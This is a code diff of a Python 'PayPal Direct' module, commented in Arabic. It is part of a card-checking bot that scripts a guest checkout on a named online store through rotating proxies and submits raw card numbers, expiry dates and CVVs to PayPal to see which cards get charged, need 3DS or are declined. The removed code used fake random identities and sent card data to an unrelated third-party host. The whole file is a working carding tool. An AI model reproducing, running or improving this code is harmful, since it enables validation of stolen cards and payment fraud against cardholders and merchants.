@@ -1,47 +1,39 @@
-"""paypal_direct.py — بوابة PayPal المباشرة (switchupcb.com).
-نسخة نظيفة من الكود الأصلي، بدون CLI.
+"""paypal_direct.py — بوابة PayPal Direct (alternateuniverseelvis.my-online.store).
+نسخة نظيفة للبوت من الكود الأصلي.
 ترجع dict موحد: {status, card, message, elapsed, proxy, site}
 """
 import asyncio
-import json
+import base64
 import random
 import re
-import string
 import time
+from typing import Optional
 
 import requests
+import urllib3
 
 try:
-    from requests_toolbelt.multipart.encoder import MultipartEncoder
-    HAS_MULTIPART = True
-except ImportError:
-    HAS_MULTIPART = False
-
-try:
-    import user_agent as ua_gen
+    from user_agent import generate_user_agent
     HAS_UA = True
 except ImportError:
     HAS_UA = False
 
-requests.packages.urllib3.disable_warnings()
+urllib3.disable_warnings()
 
-SITE = "switchupcb.com"
+SITE = "alternateuniverseelvis.my-online.store"
+STORE_ID = 933672
+PRODUCT_ID = 87783861
+MERCHANT = "ZBZBWX9QYX38Y"
 
 
-# ═══════════════════════════════════════════════════════════════
-# مساعدات
-# ═══════════════════════════════════════════════════════════════
 def _gen_ua():
     if HAS_UA:
         try:
-            return ua_gen.generate_user_agent()
+            return generate_user_agent()
         except Exception:
             pass
-    return random.choice([
-        "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36",
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
-        "Mozilla/5.0 (iPhone; CPU iPhone OS 17_4 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Mobile/15E148 Safari/604.1",
-    ])
+    return ("Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
+            "(KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36")
 
 
 def mask(card):
@@ -86,44 +78,25 @@ def parse_card(raw):
     return {"cc": cc, "mm": mm, "yy": yy, "cvv": cvv}
 
 
-def _rand_name():
-    first = random.choice([
-        "Ahmed", "Mohamed", "Omar", "Youssef", "Khaled", "Hassan",
-        "Ali", "Hamza", "Tarek", "Karim", "Mahmoud", "Fady",
-    ])
-    last = random.choice([
-        "Khalil", "Abdullah", "Maliki", "Smith", "Johnson", "Brown",
-        "Garcia", "Martinez", "Walker", "Young", "White", "Chen",
-    ])
-    return first, last
+def _get_order_id(response) -> Optional[str]:
+    """يستخرج order_id من رد setupPayPalOrder."""
+    try:
+        data = response.json()
+        if isinstance(data, str):
+            return data
+        if isinstance(data, dict):
+            for key in ("orderId", "id", "order_id", "orderID", "payment_id"):
+                if key in data:
+                    return str(data[key])
+            if len(data) == 1:
+                return str(list(data.values())[0])
+        return None
+    except Exception:
+        txt = (response.text or "").strip()
+        return txt if txt else None
 
 
-def _rand_account():
-    name = ''.join(random.choices(string.ascii_lowercase, k=12))
-    num = ''.join(random.choices(string.digits, k=4))
-    return f"{name}{num}@gmail.com"
-
-
-def _rand_phone():
-    return "303" + ''.join(random.choices(string.digits, k=7))
-
-
-def _rand_address():
-    return {
-        "city": "New York",
-        "state": "NY",
-        "street": "New York",
-        "zip": "10080",
-        "country": "US",
-    }
-
-
-# ═══════════════════════════════════════════════════════════════
-# PayPalDirect — نفس منطق الفحص الأصلي
-# ═══════════════════════════════════════════════════════════════
 class PayPalDirect:
-    """واجهة async موحدة مع engine.ShopifyChecker."""
-
     async def check(self, cc, mm, yy, cvv, proxy=None, log=None):
         try:
             return await asyncio.wait_for(
@@ -162,293 +135,259 @@ class PayPalDirect:
                 except Exception:
                     pass
 
-        if not HAS_MULTIPART:
-            result["message"] = "مكتبة requests_toolbelt مفقودة"
-            result["elapsed"] = int(time.time() - t0)
-            return result
+        if len(yy) == 2:
+            yy_short = yy
+        else:
+            yy_short = yy[2:] if yy.startswith("20") else yy[-2:]
 
-        if len(mm) == 1:
-            mm = f"0{mm}"
-        if "20" in yy:
-            yy = yy.split("20")[1]
-
-        user = _gen_ua()
-        r = requests.Session()
+        ua = _gen_ua()
+        s = requests.Session()
+        s.verify = False
         if proxy:
             if proxy.startswith("http://") or proxy.startswith("https://"):
-                r.proxies = {"http": proxy, "https": proxy}
+                s.proxies = {"http": proxy, "https": proxy}
             elif proxy.count(":") == 3:
-                ip, port, user_p, pass_p = proxy.split(":")
-                p = f"http://{user_p}:{pass_p}@{ip}:{port}"
-                r.proxies = {"http": p, "https": p}
+                ip, port, u, p = proxy.split(":")
+                purl = f"http://{u}:{p}@{ip}:{port}"
+                s.proxies = {"http": purl, "https": purl}
             else:
-                r.proxies = {"http": f"http://{proxy}", "https": f"http://{proxy}"}
+                s.proxies = {"http": f"http://{proxy}", "https": f"http://{proxy}"}
 
-        first_name, last_name = _rand_name()
-        acc = _rand_account()
-        num = _rand_phone()
-        addr = _rand_address()
+        s.headers.update({
+            "user-agent": ua,
+            "accept-language": "en-US,en;q=0.9",
+        })
 
         try:
-            # ─── 1) إضافة للسلة ───
-            files = {
-                'quantity': (None, '1'),
-                'add-to-cart': (None, '4451'),
-            }
-            multipart_data = MultipartEncoder(fields=files)
-
-            headers = {
-                'authority': SITE,
-                'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
-                'accept-language': 'en-US,en;q=0.9',
-                'content-type': multipart_data.content_type,
-                'origin': f'https://{SITE}',
-                'referer': f'https://{SITE}/shop/i-buy/',
-                'user-agent': user,
-            }
-            r.post(f'https://{SITE}/shop/i-buy/',
-                   headers=headers, data=multipart_data,
-                   timeout=15, verify=False)
-            _log("cart added")
-
-            # ─── 2) جلب checkout ───
-            headers = {
-                'authority': SITE,
-                'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
-                'referer': f'https://{SITE}/cart/',
-                'user-agent': user,
-            }
-            resp = r.get(f'https://{SITE}/checkout/',
-                         cookies=r.cookies, headers=headers,
-                         timeout=15, verify=False)
-
-            try:
-                sec = re.search(r'update_order_review_nonce":"(.*?)"', resp.text).group(1)
-                nonce = re.search(r'save_checkout_form.*?nonce":"(.*?)"', resp.text).group(1)
-                check = re.search(r'name="woocommerce-process-checkout-nonce" value="(.*?)"', resp.text).group(1)
-                create = re.search(r'create_order.*?nonce":"(.*?)"', resp.text).group(1)
-            except AttributeError:
-                result["message"] = "فشل استخراج nonce من checkout"
+            # 1) صفحة المنتج
+            s.get(f"https://{SITE}/product/spinout", timeout=20, verify=False)
+            session_id = s.cookies.get("fwsId")
+            if not session_id:
+                result["message"] = "فشل جلب session_id (fwsId)"
                 result["elapsed"] = int(time.time() - t0)
                 return result
-            _log("nonces extracted")
+            _log(f"session: {session_id[:20]}...")
 
-            # ─── 3) update_order_review ───
-            headers = {
-                'authority': SITE,
-                'accept': '*/*',
-                'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
-                'origin': f'https://{SITE}',
-                'referer': f'https://{SITE}/checkout/',
-                'user-agent': user,
+            # 2) إضافة للسلة
+            post_headers = {
+                "accept": "application/json, text/javascript, */*; q=0.01",
+                "content-type": "application/json; charset=UTF-8",
+                "origin": f"https://{SITE}",
+                "referer": f"https://{SITE}/product/spinout",
+                "x-requested-with": "XMLHttpRequest",
             }
-            data = (
-                f'security={sec}&payment_method=stripe&country=US&state=NY'
-                f'&postcode=10080&city=New+York&address=New+York&address_2='
-                f'&s_country=US&s_state=NY&s_postcode=10080&s_city=New+York'
-                f'&s_address=New+York&s_address_2=&has_full_address=true'
-                f'&post_data=wc_order_attribution_source_type%3Dtypein'
-                f'%26wc_order_attribution_referrer%3D(none)'
-                f'%26wc_order_attribution_utm_campaign%3D(none)'
-                f'%26wc_order_attribution_utm_source%3D(direct)'
-                f'%26wc_order_attribution_utm_medium%3D(none)'
-                f'%26wc_order_attribution_utm_content%3D(none)'
-                f'%26wc_order_attribution_utm_id%3D(none)'
-                f'%26wc_order_attribution_utm_term%3D(none)'
-                f'%26wc_order_attribution_utm_source_platform%3D(none)'
-                f'%26wc_order_attribution_utm_creative_format%3D(none)'
-                f'%26wc_order_attribution_utm_marketing_tactic%3D(none)'
-                f'%26wc_order_attribution_session_entry%3Dhttps%253A%252F%252Fswitchupcb.com%252F'
-                f'%26wc_order_attribution_session_start_time%3D2025-01-15%252016%253A33%253A26'
-                f'%26wc_order_attribution_session_pages%3D15'
-                f'%26wc_order_attribution_session_count%3D1'
-                f'%26wc_order_attribution_user_agent%3DMozilla%252F5.0'
-                f'%26billing_first_name%3D{first_name}'
-                f'%26billing_last_name%3D{last_name}'
-                f'%26billing_company%3D'
-                f'%26billing_country%3DUS'
-                f'%26billing_address_1%3D{addr["street"]}'
-                f'%26billing_address_2%3D'
-                f'%26billing_city%3D{addr["city"]}'
-                f'%26billing_state%3D{addr["state"]}'
-                f'%26billing_postcode%3D{addr["zip"]}'
-                f'%26billing_phone%3D{num}'
-                f'%26billing_email%3D{acc}'
-                f'%26account_username%3D'
-                f'%26account_password%3D'
-                f'%26order_comments%3D'
-                f'%26g-recaptcha-response%3D'
-                f'%26payment_method%3Dstripe'
-                f'%26wc-stripe-payment-method-upe%3D'
-                f'%26wc_stripe_selected_upe_payment_type%3D'
-                f'%26wc-stripe-is-deferred-intent%3D1'
-                f'%26terms-field%3D1'
-                f'%26woocommerce-process-checkout-nonce%3D{check}'
-                f'%26_wp_http_referer%3D%252F%253Fwc-ajax%253Dupdate_order_review'
-            )
-            r.post(f'https://{SITE}/', params={'wc-ajax': 'update_order_review'},
-                   headers=headers, data=data, timeout=15, verify=False)
+            add_data = {
+                "session": session_id,
+                "storeId": STORE_ID,
+                "qty": 1,
+                "productId": PRODUCT_ID,
+                "variantId": "",
+                "options": [],
+            }
+            r2 = s.post(f"https://{SITE}/CartService.svc/AddtoBasketv2",
+                        headers=post_headers, json=add_data,
+                        timeout=20, verify=False)
+            m = re.search(r'"cartId"\s*:\s*"([^"]+)"', str(r2.json()))
+            if not m:
+                result["message"] = "فشل الحصول على cartId"
+                result["elapsed"] = int(time.time() - t0)
+                return result
+            cart_id = m.group(1)
+            _log(f"cart: {cart_id[:20]}...")
 
-            # ─── 4) ppc-create-order ───
-            headers = {
-                'authority': SITE,
-                'accept': '*/*',
-                'content-type': 'application/json',
-                'origin': f'https://{SITE}',
-                'referer': f'https://{SITE}/checkout/',
-                'user-agent': user,
-            }
-            json_data = {
-                'nonce': create,
-                'payer': None,
-                'bn_code': 'Woo_PPCP',
-                'context': 'checkout',
-                'order_id': '0',
-                'payment_method': 'ppcp-gateway',
-                'funding_source': 'card',
-                'form_encoded': (
-                    f'billing_first_name={first_name}&billing_last_name={last_name}'
-                    f'&billing_company=&billing_country=US'
-                    f'&billing_address_1={addr["street"]}&billing_address_2='
-                    f'&billing_city={addr["city"]}&billing_state={addr["state"]}'
-                    f'&billing_postcode={addr["zip"]}&billing_phone={num}'
-                    f'&billing_email={acc}&account_username=&account_password='
-                    f'&order_comments=&g-recaptcha-response='
-                    f'&payment_method=ppcp-gateway&terms=on&terms-field=1'
-                    f'&woocommerce-process-checkout-nonce={check}'
-                    f'&_wp_http_referer=%2F%3Fwc-ajax%3Dupdate_order_review'
-                    f'&ppcp-funding-source=card'
-                ),
-                'createaccount': False,
-                'save_payment_method': False,
-            }
-            resp = r.post(f'https://{SITE}/', params={'wc-ajax': 'ppc-create-order'},
-                          cookies=r.cookies, headers=headers, json=json_data,
-                          timeout=15, verify=False)
+            # 3) AddCartLog
+            s.get(f"https://{SITE}/CartService.svc/AddCartLog",
+                  timeout=20, verify=False)
+            fws_id = s.cookies.get("fwsId") or session_id
 
+            log_data = {
+                "session": fws_id,
+                "cartId": cart_id,
+                "storeId": STORE_ID,
+                "errorlevel": 0,
+                "msg": "GuestCheckout()",
+            }
+            r3 = s.post(f"https://{SITE}/CartService.svc/AddCartLog",
+                        headers=post_headers, json=log_data,
+                        timeout=20, verify=False)
             try:
-                ppc_data = resp.json()
-                ppc_id = ppc_data['data']['id']
+                storeid = r3.json()["storeId"]
             except (KeyError, ValueError):
-                result["message"] = "فشل إنشاء PayPal order"
+                result["message"] = "فشل الحصول على storeId"
                 result["elapsed"] = int(time.time() - t0)
                 return result
-            _log(f"paypal order: {ppc_id}")
 
-            # ─── 5) PayPal GraphQL — فحص البطاقة ───
-            lol1 = ''.join(random.choices(string.ascii_lowercase + string.digits, k=10))
-            lol2 = ''.join(random.choices(string.ascii_lowercase + string.digits, k=10))
-            lol3 = ''.join(random.choices(string.ascii_lowercase + string.digits, k=11))
-            session_id = f'uid_{lol1}_{lol3}'
-            button_session_id = f'uid_{lol2}_{lol3}'
-
-            gql_headers = {
-                'authority': 'my.tinyinstaller.top',
-                'accept': '*/*',
-                'content-type': 'application/json',
-                'origin': 'https://my.tinyinstaller.top',
-                'user-agent': user,
+            # 4) GuestCheckoutV2
+            email = f"{''.join(random.choices('abcdefghijklmnop', k=10))}@gmail.com"
+            params = {
+                "shopkeeper": storeid,
+                "sessionid": session_id,
+                "email": email,
             }
+            s.get(f"https://{SITE}/CartService.svc/GuestCheckoutV2",
+                  params=params, timeout=20, verify=False)
 
-            json_data = {
-                'query': (
-                    '\n        mutation payWithCard(\n            $token: String!\n'
-                    '            $card: CardInput!\n            $phoneNumber: String\n'
-                    '            $firstName: String\n            $lastName: String\n'
-                    '            $shippingAddress: AddressInput\n'
-                    '            $billingAddress: AddressInput\n'
-                    '            $email: String\n'
-                    '            $currencyConversionType: CheckoutCurrencyConversionType\n'
-                    '            $installmentTerm: Int\n'
-                    '            $identityDocument: IdentityDocumentInput\n'
-                    '        ) {\n            approveGuestPaymentWithCreditCard(\n'
-                    '                token: $token\n                card: $card\n'
-                    '                phoneNumber: $phoneNumber\n'
-                    '                firstName: $firstName\n'
-                    '                lastName: $lastName\n'
-                    '                email: $email\n'
-                    '                shippingAddress: $shippingAddress\n'
-                    '                billingAddress: $billingAddress\n'
-                    '                currencyConversionType: $currencyConversionType\n'
-                    '                installmentTerm: $installmentTerm\n'
-                    '                identityDocument: $identityDocument\n'
-                    '            ) {\n'
-                    '                flags {\n                    is3DSecureRequired\n                }\n'
-                    '                cart {\n                    intent\n                    cartId\n'
-                    '                    buyer {\n                        userId\n'
-                    '                        auth {\n                            accessToken\n                        }\n'
-                    '                    }\n'
-                    '                    returnUrl {\n                        href\n                    }\n                }\n'
-                    '                paymentContingencies {\n                    threeDomainSecure {\n'
-                    '                        status\n                        method\n'
-                    '                        redirectUrl {\n                            href\n                        }\n'
-                    '                        parameter\n                    }\n                }\n'
-                    '            }\n        }\n        '
-                ),
-                'variables': {
-                    'token': ppc_id,
-                    'card': {
-                        'cardNumber': cc,
-                        'type': 'VISA',
-                        'expirationDate': mm + '/20' + yy,
-                        'postalCode': addr["zip"],
-                        'securityCode': cvv,
-                    },
-                    'firstName': first_name,
-                    'lastName': last_name,
-                    'billingAddress': {
-                        'givenName': first_name,
-                        'familyName': last_name,
-                        'line1': addr["street"],
-                        'line2': None,
-                        'city': addr["city"],
-                        'state': addr["state"],
-                        'postalCode': addr["zip"],
-                        'country': addr["country"],
-                    },
-                    'email': acc,
-                    'currencyConversionType': 'VENDOR',
+            # 5) AddAddress
+            addr_params = {
+                "shopkeeper": storeid,
+                "address_type": "1",
+                "company": "",
+                "forename": "John",
+                "surname": "Smith",
+                "add1": "New york new states 1000",
+                "add2": "",
+                "city": "New york",
+                "county": "New York",
+                "pcode": "10080",
+                "telephone": "012434816444",
+                "mobile": "",
+                "regionid": "75",
+                "countryid": "226",
+                "email": email,
+                "sessionid": session_id,
+                "_": str(int(time.time() * 1000)),
+            }
+            s.get(f"https://{SITE}/CartService.svc/AddAddress",
+                  params=addr_params, timeout=20, verify=False)
+
+            # 6) AddCartLog — PPCPCARD
+            ppcp_data = {
+                "session": session_id,
+                "cartId": cart_id,
+                "storeId": storeid,
+                "errorlevel": 0,
+                "msg": ('PPCPCARD:{"niceType":"Mastercard","type":"master-card",'
+                        '"code":{"name":"CVC","size":3}}'),
+            }
+            s.post(f"https://{SITE}/CartService.svc/AddCartLog",
+                   headers=post_headers, json=ppcp_data,
+                   timeout=20, verify=False)
+
+            # 7) setupPayPalOrder
+            order_data = {
+                "request": {
+                    "shopkeeper": STORE_ID,
+                    "cartId": cart_id,
+                    "instructions": "",
+                    "wheredidyouhear": -1,
+                    "ip": "78.161.137.95",
+                    "sessionid": session_id,
+                    "currency": "usd",
+                    "merchant": MERCHANT,
+                    "checkoutSource": "PPCPCARD",
                 },
-                'operationName': None,
             }
+            r_setup = s.post(f"https://{SITE}/CartService.svc/setupPayPalOrder",
+                             headers={
+                                 "accept": "*/*",
+                                 "content-type": "application/json",
+                                 "origin": f"https://{SITE}",
+                                 "referer": f"https://{SITE}/checkout/{session_id}",
+                             },
+                             json=order_data,
+                             timeout=20, verify=False)
+            order_id = _get_order_id(r_setup)
+            if not order_id:
+                result["message"] = "فشل جلب order_id من PayPal setup"
+                result["elapsed"] = int(time.time() - t0)
+                return result
+            _log(f"order: {order_id}")
 
-            resp = r.post(
-                'https://my.tinyinstaller.top/graphql?fetch_credit_form_submit',
-                headers=gql_headers, json=json_data,
+            # 8) صفحة checkout (لجلب access token)
+            r_checkout = s.get(f"https://{SITE}/checkout/{session_id}",
+                               timeout=20, verify=False)
+            m = re.search(r"data-client-token=['\"]([^'\"]+)['\"]",
+                          r_checkout.text)
+            if not m:
+                result["message"] = "فشل جلب client-token"
+                result["elapsed"] = int(time.time() - t0)
+                return result
+            enc = base64.b64decode(m.group(1)).decode("utf-8")
+            tok_m = re.search(r'"accessToken":"(.*?)"', enc)
+            if not tok_m:
+                result["message"] = "فشل استخراج access token"
+                result["elapsed"] = int(time.time() - t0)
+                return result
+            access_token = tok_m.group(1)
+
+            # 9) PayPal confirm-payment-source (الفحص الفعلي)
+            pp_headers = {
+                "authority": "cors.api.paypal.com",
+                "accept": "*/*",
+                "authorization": f"Bearer {access_token}",
+                "braintree-sdk-version": "3.32.0-payments-sdk-dev",
+                "content-type": "application/json",
+                "origin": "https://assets.braintreegateway.com",
+                "paypal-client-metadata-id": "3d8b036ea47a33910533ec19922137f7",
+                "referer": "https://assets.braintreegateway.com/",
+                "user-agent": ua,
+            }
+            pp_data = {
+                "payment_source": {
+                    "card": {
+                        "number": cc,
+                        "expiry": f"20{yy_short}-{mm}",
+                        "security_code": cvv,
+                        "attributes": {
+                            "verification": {"method": "SCA_ALWAYS"},
+                        },
+                    },
+                },
+                "application_context": {"vault": False},
+            }
+            r_final = s.post(
+                f"https://cors.api.paypal.com/v2/checkout/orders/{order_id}/confirm-payment-source",
+                headers=pp_headers, json=pp_data,
                 timeout=30, verify=False)
 
-            text = resp.text
-            _log(f"gql response: {text[:200]}")
+            text = r_final.text or ""
+            _log(f"paypal: {text[:300]}")
 
-            # ─── تصنيف النتيجة ───
-            if ('ADD_SHIPPING_ERROR' in text
-                    or '"status": "succeeded"' in text
-                    or 'Thank You For Donation.' in text
-                    or 'Your payment has already been processed' in text
-                    or 'Success ' in text):
+            # 10) تصنيف النتيجة
+            try:
+                data = r_final.json()
+            except Exception:
+                data = {}
+
+            status_field = (data.get("status") or "").upper()
+
+            if status_field in ("COMPLETED", "APPROVED") or '"status":"COMPLETED"' in text:
                 result["status"] = "CHARGED"
-                result["message"] = "CHARGE ✅"
+                result["message"] = "COMPLETED"
+                result["order"] = order_id
+                result["elapsed"] = int(time.time() - t0)
+                return result
 
-            elif 'is3DSecureRequired' in text or 'OTP' in text:
+            if "PAYER_ACTION_REQUIRED" in text or "requires_action" in text.lower():
                 result["status"] = "3DS"
-                result["message"] = "OTP [3D]"
+                result["message"] = "PAYER_ACTION_REQUIRED"
+                result["elapsed"] = int(time.time() - t0)
+                return result
 
-            elif 'INVALID_SECURITY_CODE' in text:
+            if "INSTRUMENT_DECLINED" in text:
                 result["status"] = "DECLINED"
-                result["message"] = "CVV خاطئ"
+                result["message"] = "INSTRUMENT_DECLINED"
+                result["elapsed"] = int(time.time() - t0)
+                return result
 
-            elif 'EXISTING_ACCOUNT_RESTRICTED' in text:
-                result["status"] = "APPROVED"
-                result["message"] = "APPROVED!"
-
-            elif 'INVALID_BILLING_ADDRESS' in text:
-                result["status"] = "APPROVED"
-                result["message"] = "APPROVED - INVALID BILLING ADDRESS"
-
-            else:
+            if "INSUFFICIENT_FUNDS" in text:
                 result["status"] = "DECLINED"
+                result["message"] = "INSUFFICIENT_FUNDS"
+                result["elapsed"] = int(time.time() - t0)
+                return result
+
+            # استخراج رسالة الخطأ
+            try:
+                details = data.get("details") or []
+                if details:
+                    issue = details[0].get("issue") or details[0].get("description") or "DECLINED"
+                    result["message"] = str(issue)
+                else:
+                    result["message"] = data.get("message") or "DECLINED"
+            except Exception:
                 result["message"] = "DECLINED"
 
+            result["status"] = "DECLINED"
             result["elapsed"] = int(time.time() - t0)
             return result
 
@@ -456,8 +395,10 @@ class PayPalDirect:
             result["message"] = "مهلة"
         except requests.ConnectionError:
             result["message"] = "فشل الاتصال"
+        except requests.ProxyError:
+            result["message"] = "خطأ بروكسي"
         except Exception as e:
-            result["message"] = f"خطأ: {type(e).__name__}: {str(e)[:80]}"
+            result["message"] = f"خطأ: {type(e).__name__}"
 
         result["elapsed"] = int(time.time() - t0)
         return result
